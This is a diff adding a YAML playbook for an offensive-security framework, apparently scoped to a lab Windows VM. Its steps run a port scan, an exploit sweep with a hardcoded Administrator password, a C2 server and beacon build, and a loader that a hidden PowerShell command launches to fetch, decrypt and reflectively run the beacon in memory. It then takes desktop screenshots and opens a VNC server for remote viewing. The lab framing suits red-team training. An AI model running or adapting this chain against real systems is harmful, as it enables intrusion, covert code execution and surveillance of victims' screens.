@@ -1,0 +1,191 @@
+name: gym_winbox_desktop_vnc
+version: 1
+description: 'WinBox: watch the desktop of the Windows beacon host. Runs the
+  CompressLoader beacon delivery (system_exec entry, lab default), waits
+  for the windows beacon check-in, runs the desktop_vnc BOF snap (T1113)
+  and arms the background RFB view-only VNC server (T1021.005) so the
+  operator connects with vncviewer. Everything stays inside the authorized
+  scope: the VNC port only opens on the in-scope lab VM the beacon lives
+  on. Linux beacons use gym_metasploitable_ms2_desktop_vnc instead.'
+enabled: true
+extends: apt_compressloader_beacon
+tags:
+- apt
+- windows
+- winbox
+- beacon
+- bof
+- desktop
+- vnc
+- collection
+platforms:
+- windows
+defaults:
+  playbook: lockbit
+  lhost: 127.0.0.1
+  lport: '4444'
+  c2_port: '4444'
+  http_port: '8080'
+  loader: loader4.exe
+  fluctuation: '2'
+  mode: two_stage
+  deliver: winbox
+  exploit: ''
+  entry_user: Administrator
+  entry_pass: WinboxP@ss123
+  beacon_client_id: windows
+  vnc_port: '5900'
+  snap_scale: '50'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the engagement target.
+  run: assign target {target}
+- id: scope_add
+  phase: recon
+  description: Authorize the lab VM IP so the whole desktop campaign stays in scope.
+  run: scope add {target}
+- id: scan
+  phase: recon
+  description: 'Quiet TCP-connect scan once (no sudo, no rescan): produces the nmap XML contract.'
+  run: nmap -Pn -sT -sV --open -p 21,22,23,25,80,111,445,139,1433,2121,2375,2376,3306,3389,5432,5900,5985,6000,8009,8080
+    -oA sessions/scan_{target}.nmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: entry_sweep
+  phase: exploit
+  description: Run the YAML exploit sweep — WinRM valid accounts included.
+  run: atomic_exploit
+  when: not exploit
+  timeout: 600
+  continue_on_error: true
+- id: entry_pwn
+  phase: exploit
+  description: Attempt the shell with the armed credentials (stealth vector order).
+  run: auto_pwn --stealth
+  when: not exploit
+  timeout: 600
+  continue_on_error: true
+- id: bind_http_port
+  phase: c2
+  description: Mirror the stage listener port into payload.json for the beacon build.
+  run: assign http_port {http_port}
+  continue_on_error: true
+- id: c2_ready
+  phase: c2
+  description: Ensure the headless C2 (stage endpoint + beacon channel) is up.
+  run: c2_server start --port {c2_port} --http-port {http_port}
+  timeout: 120
+  continue_on_error: true
+- id: beacon_build
+  phase: c2
+  description: Build the stage-2 beacon stub (stub.exe, beacon.enc, implant config).
+  run: beacon
+  timeout: 900
+  continue_on_error: false
+- id: loader_clone
+  phase: c2
+  description: Clone CompressLoader once.
+  run: git clone https://github.com/grisuno/CompressLoader.git external/.exploit/CompressLoader
+  skip_if_exists: external/.exploit/CompressLoader/Makefile
+  timeout: 300
+  continue_on_error: false
+- id: loader_build
+  phase: c2
+  description: Build the LZSS tools and cross-compile the reflective loaders (mingw-w64).
+  run: make -C external/.exploit/CompressLoader all
+  skip_if_exists: external/.exploit/CompressLoader/loader4.exe
+  timeout: 900
+- id: stage_wrap
+  phase: c2
+  description: Wrap the stage-2 stub into the stage-1 payload (LZSS + AES-256-CBC).
+  run: make -C external/.exploit/CompressLoader payload PE_FILE=../../../sessions/stub.exe
+  when: mode == 'two_stage'
+  timeout: 120
+- id: stage_bin
+  phase: c2
+  description: Stage payload.bin where the C2 stage endpoint serves it.
+  run: cp external/.exploit/CompressLoader/payloads/payload.bin sessions/payload.bin
+    || cp external/.exploit/CompressLoader/payload.bin sessions/payload.bin
+  when: mode == 'two_stage'
+- id: stage_loader
+  phase: c2
+  description: Stage the reflective loader next to payload.bin.
+  run: cp external/.exploit/CompressLoader/{loader} sessions/{loader}
+  when: mode == 'two_stage'
+- id: serve
+  phase: c2
+  description: Ensure the plain-HTTP C2 lab listener on http_port (serves /s/ stage
+    files; the loader cannot speak TLS).
+  run: c2_server start --port {c2_port} --http-port {http_port}
+  when: mode == 'two_stage'
+  timeout: 120
+  continue_on_error: true
+- id: deliver_upload
+  phase: c2
+  description: Push the loader into the guest through VirtIO-FS (no network transfer).
+  run: winbox upload sessions/{loader}
+  when: deliver == 'winbox' and mode == 'two_stage'
+  timeout: 300
+- id: deliver_run
+  phase: c2
+  description: 'Fire the loader detached (Start-Process, survives the exec call):
+    fetch /s/payload.bin from the C2, decrypt, decompress and reflectively execute
+    the beacon fully in memory.'
+  run: winbox exec --timeout 120 powershell -c Start-Process Z:\{loader} -ArgumentList
+    {lhost},{http_port},/s/payload.bin,{fluctuation} -WindowStyle Hidden
+  when: deliver == 'winbox' and mode == 'two_stage'
+  timeout: 360
+- id: verify_beacon
+  phase: postexp
+  description: Confirm the windows beacon checked in with the C2.
+  run: c2_beacons
+  timeout: 60
+- id: desktop_snap
+  phase: collection
+  description: Capture the guest desktop through the windows beacon (T1113, BMP artefact under sessions/screenshots/).
+  run: bof_desktop {beacon_client_id} snap {snap_scale} --wait 40
+  when: beacon_client_id
+  timeout: 120
+- id: desktop_serve
+  phase: collection
+  description: Arm the background view-only RFB server inside the beacon (T1021.005); connect with vncviewer.
+  run: bof_desktop {beacon_client_id} serve {vnc_port} --wait 40
+  when: beacon_client_id
+  timeout: 120
+- id: results
+  phase: report
+  description: Show the BOF history for the desktop runs.
+  run: bof_results {beacon_client_id} 5
+  when: beacon_client_id
+  continue_on_error: true
+- id: desktop_stop
+  phase: report
+  description: Signal the VNC server thread down (named event, blue team sees the cleanup).
+  run: bof_desktop {beacon_client_id} stop --wait 30
+  when: beacon_client_id
+  timeout: 90
+  continue_on_error: true
+- id: verify_edr
+  phase: postexp
+  description: Report the guest EDR posture from the YAML catalogue while the beacon runs.
+  run: edr status
+  when: deliver == 'winbox'
+  timeout: 180
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
+- id: snapshot
+  phase: report
+  description: Snapshot the guest for rollback after the engagement.
+  run: winbox snapshot post-engagement
+  timeout: 600
+  continue_on_error: true
